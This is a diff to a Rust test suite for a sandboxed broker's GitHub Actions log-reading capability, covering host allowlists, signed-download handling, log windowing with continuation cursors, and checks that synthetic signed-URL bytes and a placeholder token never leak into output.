@@ -163,6 +163,79 @@ async fn invoke_with_stdin(
             stream.write_all(&body).await.expect("response body");
         }
     });
+    let (result, stdout) = invoke_component(
+        id,
+        input,
+        stdin,
+        HttpConstraints {
+            allowed_hosts: vec![
+                base.strip_prefix("http://")
+                    .expect("HTTP")
+                    .strip_suffix("/gh")
+                    .expect("prefix")
+                    .to_owned(),
+            ],
+            allowed_methods: vec!["GET".into(), "POST".into(), "PUT".into(), "DELETE".into()],
+            max_requests: 32,
+            max_request_bytes: 1024 * 1024,
+            max_response_bytes: 4 * 1024 * 1024,
+            allow_plaintext_loopback: true,
+            propagate_trace: false,
+            signed_download: None,
+            request_templates: vec![],
+        },
+        TestImports {
+            settings: Some(json!({"baseUrl":base}).to_string()),
+            assets: (id == "gh.actions.logs.read").then(|| {
+                dekopon_http_host::asset::AssetDirectory::new(std::env::temp_dir(), 131072)
+            }),
+            ..Default::default()
+        },
+    )
+    .await;
+    server.abort();
+    let error = server
+        .await
+        .expect_err("the script waits for any unexpected request");
+    assert!(error.is_cancelled(), "HTTP script failed: {error}");
+    assert_eq!(seen.load(std::sync::atomic::Ordering::SeqCst), expected);
+    match result {
+        Ok(output) => {
+            assert_eq!(output.http_calls.len(), expected);
+            (0, output.stderr, stdout)
+        }
+        Err(failure) => {
+            assert_eq!(failure.http_calls.len(), expected);
+            match *failure.error {
+                BrokerHostError::ProviderFailure { status, stderr, .. } => (status, stderr, stdout),
+                BrokerHostError::HostCallRejected {
+                    reason:
+                        dekopon_broker_host::HostCallRejection::Http(
+                            dekopon_http_host::PolicyViolation::Denied,
+                        ),
+                    ..
+                } if id == "gh.actions.logs.read" => {
+                    (3, "host denied signed download\n".into(), stdout)
+                }
+                other => panic!("unexpected host failure: {other:?}"),
+            }
+        }
+    }
+}
+
+async fn invoke_component(
+    id: &str,
+    input: Value,
+    stdin: Option<Vec<u8>>,
+    http: HttpConstraints,
+    imports: TestImports,
+) -> (
+    Result<
+        dekopon_broker_host::BrokerInvocationOutput,
+        dekopon_broker_host::BrokerInvocationFailure,
+    >,
+    Vec<u8>,
+) {
     let proposal = ProposedInvocation::new(
         "have-flags".parse().expect("grant"),
         id.parse().expect("capability"),
@@ -181,28 +254,7 @@ async fn invoke_with_stdin(
             "a".repeat(64),
             ExecutionConstraints {
                 timeout_ms: 30000,
-                http: Some(HttpConstraints {
-                    allowed_hosts: vec![
-                        base.strip_prefix("http://")
-                            .expect("HTTP")
-                            .strip_suffix("/gh")
-                            .expect("prefix")
-                            .to_owned(),
-                    ],
-                    allowed_methods: vec![
-                        "GET".into(),
-                        "POST".into(),
-                        "PUT".into(),
-                        "DELETE".into(),
-                    ],
-                    max_requests: 32,
-                    max_request_bytes: 1024 * 1024,
-                    max_response_bytes: 4 * 1024 * 1024,
-                    allow_plaintext_loopback: true,
-                    propagate_trace: false,
-                    signed_download: None,
-                    request_templates: vec![],
-                }),
+                http: Some(http),
                 asset: None,
                 storage: None,
                 secret_use: None,
@@ -232,44 +284,11 @@ async fn invoke_with_stdin(
                 }),
                 ..Default::default()
             },
-            Some(&TestImports {
-                settings: Some(json!({"baseUrl":base}).to_string()),
-                assets: (id == "gh.actions.logs.read").then(|| {
-                    dekopon_http_host::asset::AssetDirectory::new(std::env::temp_dir(), 131072)
-                }),
-                ..Default::default()
-            }),
+            Some(&imports),
         )
         .await;
     let stdout = capture.await.expect("capture joined");
-    server.abort();
-    let error = server
-        .await
-        .expect_err("the script waits for any unexpected request");
-    assert!(error.is_cancelled(), "HTTP script failed: {error}");
-    assert_eq!(seen.load(std::sync::atomic::Ordering::SeqCst), expected);
-    match result {
-        Ok(output) => {
-            assert_eq!(output.http_calls.len(), expected);
-            (0, String::new(), stdout)
-        }
-        Err(failure) => {
-            assert_eq!(failure.http_calls.len(), expected);
-            match *failure.error {
-                BrokerHostError::ProviderFailure { status, stderr, .. } => (status, stderr, stdout),
-                BrokerHostError::HostCallRejected {
-                    reason:
-                        dekopon_broker_host::HostCallRejection::Http(
-                            dekopon_http_host::PolicyViolation::Denied,
-                        ),
-                    ..
-                } if id == "gh.actions.logs.read" => {
-                    (3, "host denied signed download\n".into(), stdout)
-                }
-                other => panic!("unexpected host failure: {other:?}"),
-            }
-        }
-    }
+    (result, stdout)
 }
 
 fn exchange(path: &str, method: &str, body: Value, response: Value) -> Value {
@@ -1358,15 +1377,7 @@ async fn log_flags_propose_their_own_capability_and_read_only_selected_attempt_m
             let (status, error, out) = invoke(capability.as_str(), input, steps).await;
             assert_eq!(status, 8);
             assert_eq!(error, "job still running; logs not final.\n");
-            let value: Value = serde_json::from_slice(&out).unwrap();
-            assert_eq!(value["jobs"][0]["outcome"], "job-running");
-            assert_eq!(value["jobs"][0]["jobId"], 11);
-            assert_eq!(value["attempt"], 1);
-            assert_eq!(value["headSha"], "a".repeat(40));
-            assert_eq!(value["metadataRequests"], 4);
-            assert_eq!(value["downloadCalls"], 0);
-            assert_eq!(value["complete"], false);
-            assert_eq!(value["collectionComplete"], false);
+            assert!(out.is_empty());
         }
     }
 }
@@ -1421,7 +1432,7 @@ async fn log_inputs_and_conflicting_flags_refuse_without_any_request() {
 }
 
 #[tokio::test(flavor = "multi_thread")]
-async fn log_host_denial_retains_identity_and_never_presents_partial_collection_as_complete() {
+async fn log_host_denial_prints_no_log_lines() {
     for mode in ["all", "failed"] {
         let mut steps = start();
         steps.push(get(&format!("{ROOT}/actions/jobs/11"), job_body(2, true)));
@@ -1433,12 +1444,7 @@ async fn log_host_denial_retains_identity_and_never_presents_partial_collection_
         .await;
         assert_eq!(status, 3);
         assert_eq!(error, "host denied signed download\n");
-        let value: Value = serde_json::from_slice(&out).unwrap();
-        assert_eq!(value["jobs"][0]["outcome"], "permission-denied");
-        assert_eq!(value["downloadCalls"], 1);
-        assert_eq!(value["requestsReserved"], 7);
-        assert_eq!(value["complete"], false);
-        assert_eq!(value["collectionComplete"], false);
+        assert!(out.is_empty());
     }
 }
 
@@ -1469,20 +1475,16 @@ async fn failed_log_collection_stops_metadata_at_ten_job_pages_without_annotatio
     )
     .await;
     assert_eq!(status, 3);
-    let value: Value = serde_json::from_slice(&out).unwrap();
-    assert_eq!(value["metadataRequests"], 13);
-    assert_eq!(value["downloadCalls"], 0);
-    assert_eq!(value["collectionComplete"], false);
+    assert!(out.is_empty());
 }
 
 #[tokio::test(flavor = "multi_thread")]
 async fn log_cursor_proposes_an_opaque_continuation_and_pins_its_job_and_attempt() {
     for (flag, mode) in [("--log", "all"), ("--log-failed", "failed")] {
         let raw = format!(
-            r#"{{"v":1,"owner":"octo","repo":"hello","run":7,"job":11,"attempt":1,"sha":"{}","mode":"{}","start":0,"end":20,"total":20,"next":1,"digest":"{}"}}"#,
+            r#"{{"v":2,"owner":"octo","repo":"hello","run":7,"job":11,"attempt":1,"sha":"{}","mode":"{}","before":10,"total":20}}"#,
             "a".repeat(40),
-            mode,
-            "0".repeat(64)
+            mode
         );
         let cursor = base64::engine::general_purpose::URL_SAFE_NO_PAD.encode(raw);
         let args = [
@@ -1521,11 +1523,7 @@ async fn log_cursor_proposes_an_opaque_continuation_and_pins_its_job_and_attempt
         steps.push(get(&format!("{ROOT}/actions/jobs/11"), job));
         let (status, _, out) = invoke(capability.as_str(), input, steps).await;
         assert_eq!(status, 8);
-        let output: Value = serde_json::from_slice(&out).unwrap();
-        assert_eq!(output["attempt"], 1);
-        assert_eq!(output["jobs"][0]["jobId"], 11);
-        assert_eq!(output["downloadCalls"], 0);
-        assert_eq!(output["metadataRequests"], 4);
+        assert!(out.is_empty());
     }
 }
 
@@ -1534,34 +1532,29 @@ const SIGNED: &str =
     "https://productionresultssa1.blob.core.windows.net/logs/11?sv=1&sig=SIGNEDQUERYBYTES";
 const LOGS: &str = "https://api.github.com/repos/octo/hello/actions/jobs/11/logs";
 
-fn api(status: u16, headers: &[(&str, &str)], body: Vec<u8>) -> HttpScript {
-    HttpScript::new(
-        "api.github.com",
-        "GET",
-        Response {
-            status,
-            headers: headers
-                .iter()
-                .map(|&(name, value)| {
-                    dekopon_provider_sdk::provider::Header::text(name, value).unwrap()
-                })
-                .collect(),
-            body,
-        },
-    )
+fn api(status: u16, headers: &[(&str, &str)], body: Vec<u8>) -> dekopon_http_host::Response {
+    dekopon_http_host::Response {
+        status,
+        headers: headers
+            .iter()
+            .map(|&(name, value)| dekopon_http_host::Header {
+                name: name.into(),
+                value: value.as_bytes().to_vec(),
+            })
+            .collect(),
+        body,
+    }
 }
-fn api_json(value: Value) -> HttpScript {
+fn api_json(value: Value) -> dekopon_http_host::Response {
     api(200, &[], value.to_string().into_bytes())
 }
-fn redirect(location: &str) -> HttpScript {
+fn redirect(location: &str) -> dekopon_http_host::Response {
     api(302, &[("location", location)], vec![])
 }
-fn storage(status: u16, headers: &[(&str, &str)], body: &[u8]) -> HttpScript {
-    let mut script = api(status, headers, body.to_vec());
-    script.hostname = STORAGE.to_owned();
-    script
+fn storage(status: u16, headers: &[(&str, &str)], body: &[u8]) -> dekopon_http_host::Response {
+    api(status, headers, body.to_vec())
 }
-fn job_metadata(attempt: Option<u32>, failed: bool) -> Vec<HttpScript> {
+fn job_metadata(attempt: Option<u32>, failed: bool) -> Vec<dekopon_http_host::Response> {
     let latest = attempt.unwrap_or(2);
     let mut steps = vec![api_json(json!({"id":42})), api_json(run_body(2))];
     if attempt.is_some() {
@@ -1580,13 +1573,18 @@ fn metadata_uris(attempt: Option<u32>, job: &str) -> Vec<String> {
     uris
 }
 
-type LogArgv = (Vec<&'static str>, Value, Vec<HttpScript>, Vec<String>);
+type LogArgv = (
+    Vec<&'static str>,
+    Value,
+    Vec<dekopon_http_host::Response>,
+    Vec<String>,
+);
 
 struct LogCall {
     status: u8,
     stderr: String,
-    output: Value,
-    requests: Vec<dekopon_provider_sdk_testkit::ObservedRequest>,
+    output: String,
+    requests: Vec<dekopon_http_host::test_transport::ObservedRequest>,
     rejection: Option<dekopon_http_host::PolicyViolation>,
 }
 impl LogCall {
@@ -1610,54 +1608,71 @@ impl LogCall {
             })
             .collect()
     }
-    fn job(&self) -> &Value {
-        &self.output["jobs"][0]
-    }
 }
-
-fn log_call(api: Vec<HttpScript>, storage: HttpScript, input: Value) -> LogCall {
-    let harness = Harness::<Gh>::get(component()).signed_download(api, storage, 32);
-    let requests = harness.requests();
-    let base = harness.origin().expect("signed origin").to_owned();
-    assert_eq!(base, "https://api.github.com");
-    let result = tokio::task::block_in_place(|| {
-        harness
-            .settings(json!({"baseUrl":base}))
-            .call("gh.actions.logs.read", input)
-    });
-    let requests = requests();
-    let (out, rejection) = match result {
-        Ok(out) => (out, None),
-        Err(dekopon_provider_sdk_testkit::HarnessError::Invocation(failure)) => {
-            let evidence = format!("{failure:?}");
-            match *failure.error {
-                BrokerHostError::HostCallRejected {
-                    reason: dekopon_broker_host::HostCallRejection::Http(violation),
-                    ..
-                } => (
-                    dekopon_provider_sdk_testkit::ComponentOutput {
-                        status: 3,
-                        stdout: vec![],
-                        stderr: evidence,
-                        http_calls: failure.http_calls,
-                        http_request: None,
-                        assets: Default::default(),
-                        children: vec![],
-                    },
-                    Some(violation),
-                ),
-                other => panic!("unexpected host failure: {other:?}"),
-            }
-        }
-        Err(other) => panic!("harness failure: {other:?}"),
+async fn log_call(
+    api: Vec<dekopon_http_host::Response>,
+    storage: dekopon_http_host::Response,
+    input: Value,
+) -> LogCall {
+    let hostname = "api.github.com".to_owned();
+    let transport = dekopon_http_host::test_transport::Transport::new(
+        (hostname.clone(), api),
+        (STORAGE.to_owned(), storage),
+        32,
+    );
+    let http = HttpConstraints {
+        allowed_hosts: vec![hostname.clone()],
+        allowed_methods: vec!["GET".into()],
+        max_requests: 32,
+        max_request_bytes: 65536,
+        max_response_bytes: 131072,
+        allow_plaintext_loopback: false,
+        propagate_trace: false,
+        signed_download: Some(dekopon_capability::SignedDownload::GithubActionsLogsV1),
+        request_templates: vec![],
     };
-    let evidence = format!("{:?}", out.http_calls);
-    for text in [
-        String::from_utf8_lossy(&out.stdout).into_owned(),
-        out.stderr.clone(),
-        evidence,
-    ] {
-        for secret in ["SIGNEDQUERYBYTES", "sig=", "sv=1", "/logs/11"] {
+    let imports = TestImports {
+        assets: Some(dekopon_http_host::asset::AssetDirectory::new(
+            std::env::temp_dir(),
+            131072,
+        )),
+        http_transport: Some(transport.clone()),
+        credential: Some(
+            dekopon_http_host::BoundCredential::bearer(
+                "Bearer",
+                dekopon_core::Redacted::new("synthetic-example".to_owned()),
+                vec![hostname],
+            )
+            .unwrap(),
+        ),
+        ..Default::default()
+    };
+    let (result, stdout) =
+        invoke_component("gh.actions.logs.read", input, None, http, imports).await;
+    let requests = transport.requests();
+    let (status, stderr, rejection, calls) = match result {
+        Ok(out) => (0, out.stderr, None, out.http_calls),
+        Err(failure) => match *failure.error {
+            BrokerHostError::ProviderFailure { status, stderr, .. } => {
+                (status, stderr, None, failure.http_calls)
+            }
+            BrokerHostError::HostCallRejected {
+                reason: dekopon_broker_host::HostCallRejection::Http(violation),
+                ..
+            } => (3, String::new(), Some(violation), failure.http_calls),
+            other => panic!("unexpected host failure: {other:?}"),
+        },
+    };
+    let output = String::from_utf8(stdout).unwrap();
+    assert!(stderr.len() <= 1024);
+    for text in [&output, &stderr, &format!("{calls:?}")] {
+        for secret in [
+            "SIGNEDQUERYBYTES",
+            "sig=",
+            "sv=1",
+            "/logs/11",
+            "synthetic-example",
+        ] {
             assert!(!text.contains(secret), "signed bytes escaped: {secret}");
         }
     }
@@ -1671,6 +1686,7 @@ fn log_call(api: Vec<HttpScript>, storage: HttpScript, input: Value) -> LogCall 
             "guest-sent authorization"
         );
         if request.sent.uri.starts_with(&format!("https://{STORAGE}/")) {
+            assert_eq!(request.sent.uri, SIGNED);
             assert!(
                 !request
                     .sent
@@ -1683,19 +1699,9 @@ fn log_call(api: Vec<HttpScript>, storage: HttpScript, input: Value) -> LogCall 
         assert_eq!(request.guest.method, "GET");
     }
     assert!(requests.len() <= 32);
-    assert_eq!(
-        requests.iter().filter(|r| r.guest.uri == LOGS).count(),
-        usize::from(requests.iter().any(|r| r.guest.uri == LOGS)),
-        "at most one download per window"
-    );
-    let output = if out.stdout.is_empty() {
-        Value::Null
-    } else {
-        serde_json::from_slice(&out.stdout).expect("typed log envelope")
-    };
     LogCall {
-        status: out.status,
-        stderr: out.stderr,
+        status,
+        stderr,
         output,
         requests,
         rejection,
@@ -1774,26 +1780,14 @@ async fn each_log_argv_reads_canonical_metadata_then_one_signed_download_without
         assert_eq!(input, expected, "{argv:?}");
         let metadata = scripts.len();
         scripts.push(redirect(SIGNED));
-        let call = log_call(scripts, storage(200, &[], log), input);
+        let call = log_call(scripts, storage(200, &[], log), input).await;
         assert_eq!(call.status, 0, "{argv:?}: {}", call.stderr);
         assert_eq!(call.stderr, "");
         uris.push(LOGS.to_owned());
         assert_eq!(call.guest_uris()[..metadata + 1], uris[..], "{argv:?}");
         assert_eq!(call.requests.len(), metadata + 3, "{argv:?}");
         assert_eq!(call.ranges(), ["bytes=0-0", "bytes=0-17"], "{argv:?}");
-        assert_eq!(call.output["downloadCalls"], 1);
-        assert_eq!(call.output["metadataRequests"], metadata);
-        assert_eq!(call.output["complete"], true);
-        assert_eq!(call.output["collectionComplete"], true);
-        assert_eq!(call.output["jobs"].as_array().unwrap().len(), 1);
-        let job = call.job();
-        assert_eq!(job["outcome"], "complete");
-        assert_eq!(job["runId"], 7);
-        assert_eq!(job["jobId"], 11);
-        assert_eq!(job["attempt"], if argv.contains(&"1") { 1 } else { 2 });
-        assert_eq!(job["headSha"], "a".repeat(40));
-        assert_eq!(job["text"], "line one\nline two\n");
-        assert_eq!(job["continuation"], Value::Null);
+        assert_eq!(call.output, "build\tline one\nbuild\tline two\n");
     }
 }
 
@@ -1813,7 +1807,8 @@ async fn a_skipped_job_in_an_all_jobs_log_read_sends_no_log_request_and_does_not
         scripts,
         storage(200, &[], b"line one\n"),
         json!({"owner":"octo","repo":"hello","runId":7,"mode":"all"}),
-    );
+    )
+    .await;
     assert_eq!(call.status, 0, "{}", call.stderr);
     let uris = call.guest_uris();
     let mut expected = metadata_uris(None, "/actions/runs/7/attempts/2/jobs?page=1&per_page=100");
@@ -1822,15 +1817,11 @@ async fn a_skipped_job_in_an_all_jobs_log_read_sends_no_log_request_and_does_not
     assert!(!uris.iter().any(|uri| uri.contains("/actions/jobs/12/logs")));
     assert_eq!(uris.iter().filter(|uri| uri.ends_with("/logs")).count(), 1);
     assert_eq!(uris.iter().filter(|uri| *uri == LOGS).count(), 1);
-    assert_eq!(call.output["selectedJobs"], 1);
-    assert_eq!(call.output["collectionComplete"], true);
-    assert_eq!(call.output["jobs"].as_array().unwrap().len(), 1);
-    assert_eq!(call.job()["jobId"], 11);
-    assert_eq!(call.job()["outcome"], "complete");
+    assert_eq!(call.output, "build\tline one\n");
 }
 
 #[tokio::test(flavor = "multi_thread")]
-async fn a_skipped_job_selected_by_id_sends_no_log_request_and_exits_zero_with_no_job_rows() {
+async fn a_skipped_job_selected_by_id_sends_no_log_request_and_prints_nothing() {
     let mut skipped = job_body(2, false);
     skipped["id"] = json!(12);
     skipped["conclusion"] = json!("skipped");
@@ -1845,19 +1836,19 @@ async fn a_skipped_job_selected_by_id_sends_no_log_request_and_exits_zero_with_n
         scripts,
         storage(200, &[], b""),
         json!({"owner":"octo","repo":"hello","runId":7,"mode":"all","job":12}),
-    );
+    )
+    .await;
     assert_eq!(call.status, 0, "{}", call.stderr);
     assert_eq!(call.guest_uris(), metadata_uris(None, "/actions/jobs/12"));
     assert!(!call.guest_uris().iter().any(|uri| uri.ends_with("/logs")));
     assert_eq!(call.requests.len(), 3);
-    assert_eq!(call.output["selectedJobs"], 0);
-    assert_eq!(call.output["jobs"], json!([]));
+    assert!(call.output.is_empty());
 }
 
 #[tokio::test(flavor = "multi_thread")]
 async fn api_storage_and_redirect_failures_keep_distinct_typed_outcomes_without_location_bytes() {
     let input = json!({"owner":"octo","repo":"hello","runId":7,"mode":"all","job":11});
-    let api_then = |status: HttpScript| {
+    let api_then = |status: dekopon_http_host::Response| {
         let mut scripts = job_metadata(None, false);
         scripts.push(status);
         scripts.push(redirect(SIGNED));
@@ -1999,22 +1990,17 @@ async fn api_storage_and_redirect_failures_keep_distinct_typed_outcomes_without_
     ] {
         let api_count = api_scripts
             .iter()
-            .position(|script| script.response.status != 200)
+            .position(|script| script.status != 200)
             .unwrap()
             + 1;
-        let call = log_call(api_scripts, storage_script, input.clone());
+        let call = log_call(api_scripts, storage_script, input.clone()).await;
         assert_eq!(call.rejection, None, "{outcome}");
         assert_eq!(
             (call.status, call.stderr.as_str()),
             (3, stderr),
             "{outcome}"
         );
-        assert_eq!(call.job()["outcome"], outcome);
-        assert_eq!(call.job()["jobId"], 11);
-        assert_eq!(call.job()["headSha"], "a".repeat(40));
-        assert_eq!(call.job()["complete"], false);
-        assert_eq!(call.output["complete"], false);
-        assert_eq!(call.output["collectionComplete"], false);
+        assert!(call.output.is_empty());
         assert_eq!(call.requests.len(), api_count + ranges, "{outcome}");
         assert_eq!(call.guest_uris()[api_count - 1], LOGS);
         assert!(call.ranges().iter().all(|range| range == "bytes=0-0"));
@@ -2045,7 +2031,7 @@ async fn api_storage_and_redirect_failures_keep_distinct_typed_outcomes_without_
             5,
         ),
     ] {
-        let call = log_call(scripts, storage_script, input.clone());
+        let call = log_call(scripts, storage_script, input.clone()).await;
         match (call.rejection, violation) {
             (
                 Some(dekopon_http_host::PolicyViolation::ByteLimit(_)),
@@ -2053,7 +2039,7 @@ async fn api_storage_and_redirect_failures_keep_distinct_typed_outcomes_without_
             ) => {}
             (actual, expected) => assert_eq!(actual, Some(expected)),
         }
-        assert_eq!(call.output, Value::Null);
+        assert!(call.output.is_empty());
         assert_eq!(call.requests.len(), requests);
         assert!(
             !call
@@ -2076,35 +2062,6 @@ fn ascii_log(length: usize) -> Vec<u8> {
         .collect()
 }
 
-fn continue_log(cursor: &str, log: &[u8]) -> LogCall {
-    let mut scripts = job_metadata(Some(2), false);
-    scripts.push(redirect(SIGNED));
-    log_call(
-        scripts,
-        storage(200, &[], log),
-        json!({"owner":"octo","repo":"hello","runId":7,"mode":"all","cursor":cursor}),
-    )
-}
-
-fn first_window(log: &[u8]) -> LogCall {
-    let mut scripts = job_metadata(None, false);
-    scripts.push(redirect(SIGNED));
-    log_call(
-        scripts,
-        storage(200, &[], log),
-        json!({"owner":"octo","repo":"hello","runId":7,"mode":"all","job":11}),
-    )
-}
-
-fn sequential_text(call: &LogCall) -> String {
-    let text = call.job()["text"].as_str().unwrap();
-    text.split("\n[dekopon: truncated;")
-        .next()
-        .and_then(|text| text.split("\n[window-limited context]\n").next())
-        .unwrap()
-        .to_owned()
-}
-
 fn assert_opaque_cursor(cursor: &str) {
     let decoded = base64::engine::general_purpose::URL_SAFE_NO_PAD
         .decode(cursor)
@@ -2122,164 +2079,333 @@ fn assert_opaque_cursor(cursor: &str) {
     }
 }
 
-#[tokio::test(flavor = "multi_thread")]
-async fn a_full_sixty_four_kib_window_probes_then_requests_one_explicit_range_and_names_its_continuation()
- {
-    let log = ascii_log(65536);
-    let call = first_window(&log);
-    assert_eq!(call.status, 0, "{}", call.stderr);
-    assert_eq!(call.ranges(), ["bytes=0-0", "bytes=0-65535"]);
-    assert_eq!(call.requests.len(), 6);
-    assert_eq!(call.output["requestsReserved"], 7);
-    let job = call.job();
-    assert_eq!(job["outcome"], "truncated");
-    assert_eq!(job["complete"], false);
-    assert_eq!(call.output["complete"], false);
-    assert_eq!(
-        job["fetched"],
-        json!({"start":0,"endExclusive":65536,"total":65536})
-    );
-    let cursor = job["continuation"].as_str().unwrap().to_owned();
-    assert_opaque_cursor(&cursor);
-    let rendered = job["renderedSpans"]
-        .as_array()
+fn labelled(name: &str, log: &[u8]) -> String {
+    std::str::from_utf8(log)
         .unwrap()
+        .split_inclusive('\n')
+        .map(|line| format!("{name}\t{line}"))
+        .collect()
+}
+
+fn failed_jobs(count: usize) -> Vec<dekopon_http_host::Response> {
+    let rows = (0..count)
+        .map(|index| {
+            let mut row = job_body(2, true);
+            row["id"] = json!(11 + index);
+            row["name"] = json!(format!("build-{index}"));
+            row
+        })
+        .collect::<Vec<_>>();
+    vec![
+        api_json(json!({"id":42})),
+        api_json(run_body(2)),
+        api_json(json!({"total_count":count,"jobs":rows})),
+    ]
+}
+
+async fn windows(input: Value, log: &[u8], jobs: Option<usize>, downloads: &[usize]) -> LogCall {
+    let (mut scripts, mut uris) = if let Some(count) = jobs {
+        (
+            failed_jobs(count),
+            metadata_uris(None, "/actions/runs/7/attempts/2/jobs?page=1&per_page=100"),
+        )
+    } else {
+        let attempt = input.get("cursor").map(|_| 2);
+        (
+            job_metadata(attempt, true),
+            metadata_uris(attempt, "/actions/jobs/11"),
+        )
+    };
+    for job in downloads {
+        scripts.push(redirect(SIGNED));
+        uris.push(format!(
+            "https://api.github.com{ROOT}/actions/jobs/{job}/logs"
+        ));
+    }
+    let call = log_call(scripts, storage(200, &[], log), input).await;
+    assert_eq!(call.rejection, None);
+    let sent = call
+        .requests
         .iter()
-        .map(|span| format!("{}-{}", span[0], span[1]))
-        .collect::<Vec<_>>()
-        .join(",");
-    let text = job["text"].as_str().unwrap();
-    assert!(text.ends_with(&format!(
-        "\n[dekopon: truncated; fetched 0-65535/65536; rendered {rendered}; continue {cursor}]\n"
-    )));
-    assert!(text.len() <= 16384);
-    let next = job["nextSourceByte"].as_u64().unwrap() as usize;
-    let call = continue_log(&cursor, &log);
-    assert_eq!(call.status, 0, "{}", call.stderr);
-    assert_eq!(call.requests.len(), 7);
-    assert_eq!(call.guest_uris()[4], LOGS);
-    assert_eq!(call.ranges().last().unwrap(), "bytes=0-65535");
-    assert!(
-        call.ranges()
-            .iter()
-            .all(|range| !range.starts_with("bytes=-"))
+        .filter(|r| r.sent.uri != SIGNED)
+        .map(|r| r.guest.uri.clone())
+        .collect::<Vec<_>>();
+    assert_eq!(sent, uris, "{}", call.stderr);
+    assert_eq!(
+        call.ranges().iter().filter(|s| *s == "bytes=0-0").count(),
+        downloads.len()
     );
-    assert_eq!(call.job()["renderedSpans"][0][0], next);
-    let advanced = call.job()["nextSourceByte"].as_u64().unwrap() as usize;
-    assert_eq!(sequential_text(&call).as_bytes(), &log[next..advanced]);
+    call
+}
+
+async fn replay(command: &str) -> Value {
+    let args = command
+        .strip_prefix("gh ")
+        .unwrap()
+        .split_ascii_whitespace()
+        .map(str::to_owned)
+        .collect::<Vec<_>>();
+    let CommandRunOutcome::Proposed {
+        capability, input, ..
+    } = registry()
+        .await
+        .run_command("gh", &args, false)
+        .await
+        .unwrap()
+    else {
+        panic!("incomplete command: {command}");
+    };
+    assert_eq!(capability.as_str(), "gh.actions.logs.read");
+    input
 }
 
 #[tokio::test(flavor = "multi_thread")]
-async fn a_thirty_two_kib_log_continues_sequentially_with_one_download_per_window_and_no_skipped_bytes()
- {
-    for log in [ascii_log(32768), vec![b'z'; 32768]] {
-        let mut call = first_window(&log);
-        let mut rendered = Vec::new();
-        let mut windows = 0;
-        loop {
-            windows += 1;
-            assert_eq!(call.status, 0, "{}", call.stderr);
-            assert_eq!(
-                call.guest_uris().iter().filter(|uri| *uri == LOGS).count(),
-                1
-            );
-            assert!(
-                call.ranges()
-                    .iter()
-                    .all(|range| !range.starts_with("bytes=-"))
-            );
-            assert_eq!(call.ranges().last().unwrap(), "bytes=0-32767");
-            let job = call.job().clone();
-            assert_eq!(
-                job["fetched"],
-                json!({"start":0,"endExclusive":32768,"total":32768})
-            );
-            assert_eq!(job["renderedSpans"][0][0], rendered.len());
-            assert!(job["text"].as_str().unwrap().len() <= 16384);
-            let next = job["nextSourceByte"].as_u64().unwrap() as usize;
-            assert!(next > rendered.len(), "continuation made progress");
-            let text = sequential_text(&call);
-            if log[0] == b'a' {
-                assert_eq!(text.as_bytes(), &log[rendered.len()..next]);
-            } else {
-                assert_eq!(
-                    text.bytes().filter(|byte| *byte == b'z').count(),
-                    next - rendered.len()
-                );
-            }
-            rendered.extend_from_slice(&log[rendered.len()..next]);
-            if job["continuation"].is_null() {
-                assert_eq!(job["outcome"], "complete");
-                assert_eq!(call.output["complete"], true);
-                break;
-            }
-            assert_eq!(job["outcome"], "truncated");
-            let cursor = job["continuation"].as_str().unwrap().to_owned();
-            assert_opaque_cursor(&cursor);
-            call = continue_log(&cursor, &log);
+async fn failed_log_prints_all_200_kb_in_order_across_line_and_utf8_boundaries() {
+    let mut log = ascii_log(200_000);
+    log[123..129].copy_from_slice(b"FAILED");
+    let edge = log.len() - 65536;
+    log[edge - 1..edge + 3].copy_from_slice("🦀".as_bytes());
+    log[400..33_000].fill(b'x');
+    let (_, input) = proposal(&["--log-failed"]).await;
+    let call = windows(input, &log, Some(1), &[11; 4]).await;
+    assert_eq!(call.status, 0, "{}", call.stderr);
+    assert!(call.stderr.is_empty());
+    assert_eq!(call.output.matches("FAILED").count(), 1);
+    assert_eq!(call.output, labelled("build-0", &log));
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn following_log_commands_recovers_every_byte_of_650_kb_once() {
+    let mut log = ascii_log(650_000);
+    let edge = log.len() - 6 * 65536;
+    log[edge - 1..edge + 3].copy_from_slice("🦀".as_bytes());
+    let (_, input) = proposal(&["--log", "--job", "11"]).await;
+    let first = windows(input, &log, None, &[11; 6]).await;
+    assert_eq!(first.status, 0, "{}", first.stderr);
+    let cut = edge.next_multiple_of(100);
+    assert_eq!(first.output, labelled("build", &log[cut..]));
+    assert_eq!(first.stderr.lines().count(), 1);
+    let command = first
+        .stderr
+        .trim_end()
+        .strip_prefix(&format!("build: {cut} bytes missing. "))
+        .unwrap();
+    assert!(command.starts_with("gh run view 7 -R octo/hello --log --log-cursor "));
+    let input = replay(command).await;
+    assert_opaque_cursor(input["cursor"].as_str().unwrap());
+    let last = windows(input, &log, None, &[11; 4]).await;
+    assert_eq!(last.status, 0, "{}", last.stderr);
+    assert!(last.stderr.is_empty());
+    assert_eq!(last.output + &first.output, labelled("build", &log));
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_line_longer_than_a_call_splits_only_between_characters_and_keeps_advancing() {
+    let mut log = vec![b'x'; 800_000];
+    let edge = log.len() - 6 * 65536;
+    log[edge - 1..edge + 3].copy_from_slice("🦀".as_bytes());
+    let (_, mut input) = proposal(&["--log-failed", "--job", "11"]).await;
+    let mut end = log.len();
+    for (count, start) in [(6, edge + 3), (5, edge + 3 - 5 * 65536), (2, 0)] {
+        let call = windows(input.clone(), &log, None, &vec![11; count]).await;
+        assert_eq!(call.status, 0, "{}", call.stderr);
+        assert_eq!(call.output, labelled("build", &log[start..end]));
+        if start == 0 {
+            assert!(call.stderr.is_empty());
+        } else {
+            let command = call
+                .stderr
+                .trim_end()
+                .strip_prefix(&format!("build: {start} bytes missing. "))
+                .unwrap();
+            input = replay(command).await;
         }
-        assert_eq!(rendered, log);
-        assert!(windows >= 3);
+        end = start;
     }
 }
 
 #[tokio::test(flavor = "multi_thread")]
-async fn tampered_cursors_send_nothing_and_a_changed_validator_is_source_changed() {
-    let log = ascii_log(32768);
-    let first = first_window(&log);
-    let cursor = first.job()["continuation"].as_str().unwrap().to_owned();
-    let raw = String::from_utf8(
-        base64::engine::general_purpose::URL_SAFE_NO_PAD
-            .decode(&cursor)
-            .unwrap(),
-    )
-    .unwrap();
+async fn each_failed_job_gets_its_tail_before_earlier_windows() {
+    let log = ascii_log(300_000);
+    let (_, input) = proposal(&["--log-failed"]).await;
+    let call = windows(input, &log, Some(2), &[11, 12, 11, 12, 11, 12]).await;
+    assert_eq!(call.status, 0, "{}", call.stderr);
+    let cut = (log.len() - 3 * 65536).next_multiple_of(100);
+    assert_eq!(
